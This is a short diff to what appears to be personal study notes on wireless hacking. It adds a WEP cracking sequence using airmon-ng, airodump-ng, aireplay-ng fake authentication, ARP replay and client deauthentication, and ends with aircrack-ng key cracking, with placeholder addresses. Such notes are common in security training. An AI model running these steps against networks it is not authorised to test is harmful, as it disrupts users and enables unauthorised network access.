@@ -30,11 +30,25 @@ ENC : WPA2
 AUTH: psk = personal , mgt : enterprise 
 STATION : client mac address
 
+# WEP
+
 macchanger -s mon0 : our mac address
+
+airmon-ng
+
+airmon-ng check kill
+
+airmon-ng start wlan0 3
 
 airodump-ng -c 3 --bssid <mac-address> -w clearcap mon0 : captuure data packet
 
-aireplay-ng -1 0 -e wifu -a <bssid> -h <client mac address> mon0 : fake authentication attack start with this
+aireplay-ng -1 0 -e <essid> -a <bssid> -h <my mac address> mon0 : fake authentication attack start with this
+
+aireplay-ng -3 -b <bssid> -h <my mac address> mon0 : capturing arp request
+
+aireplay-ng -0 1 -a <bssid> -c <client mac address> mon0 : deauth with 1 packet
+
+aircrack-ng -0 <filename> : crack the IV key
 
 
 
